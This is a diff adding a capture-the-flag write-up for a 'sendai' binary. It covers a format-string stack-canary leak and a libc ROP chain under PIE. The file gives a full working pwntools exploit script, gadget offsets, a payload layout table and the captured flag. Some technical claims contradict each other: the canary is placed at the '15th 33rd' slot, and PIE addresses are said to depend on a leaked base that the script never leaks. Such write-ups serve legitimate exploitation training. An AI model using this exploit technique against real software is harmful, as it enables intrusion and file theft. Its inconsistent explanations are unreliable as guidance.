@@ -1,0 +1,118 @@
+# Bonus03 — Sendai (Format String Canary Leak & ROP, PIE Enabled)
+
+## 1. Vulnerability & Binary Analysis
+
+The `sendai` binary shares the same vulnerability profile as Level 09 (`3jane`): a **Format String** bug reachable through the `SEND` command, combined with a **Stack Buffer Overflow** in the same code path.
+
+The mitigations differ from the earlier levels in one key respect:
+
+* **Canary found:** A randomized stack canary still protects the saved Return Instruction Pointer (RIP).
+* **NX Enabled:** The stack remains non-executable.
+* **PIE Enabled:** Unlike `3jane`, the binary itself is now position-independent, so its own code/data addresses shift on every run. `libc`'s base, however, is still fixed at `0x7ffff7c00000`, so the ROP gadgets can still be addressed as `base + offset` as before.
+
+The canary's position on the stack also changed: instead of the earlier offset, the leak now comes from the **15th 33rd stack slot**, reached with `%33$p`.
+
+## 2. Exploitation Strategy (Canary Leak + PIE-Aware ROP)
+
+The overall approach is identical to `3jane`/Level 09 — leak the canary through the format string, then smash the stack with a ROP chain built from `libc` gadgets — with two adjustments forced by PIE:
+
+1. **Leak the canary:** Connect, then send a format string payload (`%33$p`) through the `SEND` command to read the 33rd stack slot, which now holds the 64-bit randomized canary.
+2. **Pick writable scratch addresses carefully:** Because the binary is PIE, its data segment addresses are only known relative to the leaked/attached binary base at runtime, and the `conn` struct that lives there is large. The scratch buffers used to stage the file path and the flag contents (`0x555555558220` and `0x555555558250` in this run) are deliberately chosen **past the end of the `conn` struct**, so that writing to them during the ROP chain doesn't corrupt connection state the program still relies on mid-exploit.
+3. **Build the overflow payload:** 136 bytes of padding to reach the canary, the leaked canary value, a saved-RBP placeholder, and then the ROP chain overwriting the saved RIP.
+4. **Execute the ROP chain:** Using only `libc` gadgets (all addressed as `base + offset`), the chain performs the same four-stage sequence used in `3jane`:
+   1. **`read(0, scratch1, 23)`** — read the target file path into the first scratch buffer.
+   2. **`open(scratch1, O_RDONLY)`** — open the file, yielding a file descriptor.
+   3. **`read(fd, scratch2, 32)`** — read the file's contents (the flag) into the second scratch buffer.
+   4. **`write(1, scratch2, 32)`** — write the flag out to standard output.
+
+## 3. Exploit Script
+
+```python
+from pwn import *
+
+context.terminal=["tmux","new-window"]
+
+p=process('./sendai')
+
+#canary offset  136 +canary + rbp +rip
+p.recv()
+p.sendline(b'CONNECT:0')
+p.recv()
+p.sendline(b'SEND:0')
+
+
+p.recv()
+p.sendline(b'%33$p')
+
+p.recvuntil(b"[SENDAI] Sent: ")
+canary = int(p.recvline().strip(), 16)
+print("canary =", hex(canary))
+p.recv()
+p.sendline(b'SEND:0')
+p.recv()
+base=0x7ffff7c00000
+#payload =p64(0x7fffffffe080)
+payload = 136*b'a'
+payload += p64(canary)
+payload+= p64(base)
+payload+= p64(base+0x00000000001a13b4)
+payload+=p64(23)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(0)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0x555555558220)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(0)
+payload+=p64(base+0x0000000000099096)
+
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(0x555555558220)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(2)
+payload+=p64(base+0x0000000000099096)
+
+
+
+payload+= p64(base+0x00000000001a13b4)
+payload+=p64(32)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(3)
+payload+=p64(base+ 0x0000000000110b7d)
+payload+=p64(0x555555558250)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(0)
+payload+=p64(base+0x0000000000099096)
+
+
+#payload+= p64(base+0x00000000001a13b4)
+#payload+=p64(32)
+payload+=p64(base+0x000000000010c08d)
+payload+=p64(1)
+#payload+=p64(base+ 0x0000000000110b7d)
+#payload+=p64(0x404120)
+payload+=p64(base+0x00000000000dd337)
+payload+=p64(1)
+payload+=p64(base+0x0000000000099096)
+#gdb.attach(p,gdbscript='''b *handle_command+788''')
+
+p.sendline(payload)
+
+p.interactive()
+```
+
+### Payload Breakdown
+
+| Offset | Content | Purpose |
+|---|---|---|
+| `0x00` – `0x87` (136 bytes) | `b'a' * 136` | Padding to reach the stack canary |
+| after padding | `p64(canary)` | Leaked canary value, replayed to pass the stack-smashing check |
+| next 8 bytes | `p64(base)` | Saved-RBP placeholder |
+| remainder | ROP chain (`libc` gadgets, all `base + offset`) | Four-stage `read` → `open` → `read` → `write` sequence, using scratch addresses `0x555555558220` / `0x555555558250` placed deliberately past the large `conn` struct in the binary's data segment |
+
+## 4. Flag Retrieval
+
+Executing the adjusted payload leaks the canary from the new offset (`%33$p`), bypasses stack protection, and routes execution through the chained `libc` gadgets — using PIE-safe scratch addresses outside the `conn` struct — to dump the target password file.
+
+**Flag Captured:** `mrc2jp0jsvklrfhjsh5uuwmk26yzyxgq`
